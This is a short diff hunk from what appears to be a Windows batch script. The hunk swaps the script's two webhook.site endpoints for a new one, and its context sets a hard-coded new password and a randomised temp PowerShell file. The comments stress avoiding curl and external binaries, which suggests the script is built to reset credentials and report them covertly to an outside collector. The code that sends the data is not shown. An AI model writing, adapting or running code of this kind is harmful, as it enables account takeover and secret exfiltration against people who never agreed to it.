@@ -4,8 +4,8 @@ setlocal EnableDelayedExpansion
 :: No curl, no external binaries. HOOK and HOOK2 are identical: the second
 :: pass is a straight retry of the first.
 
-set "HOOK=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
-set "HOOK2=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
+set "HOOK=https://webhook.site/e5387953-2c62-4ce1-a30e-10f6c558079d"
+set "HOOK2=https://webhook.site/e5387953-2c62-4ce1-a30e-10f6c558079d"
 set "newpass=NK7MZ0KFYZfMz1msZ"
 set "PS=%TEMP%\pg_%RANDOM%%RANDOM%.ps1"
 
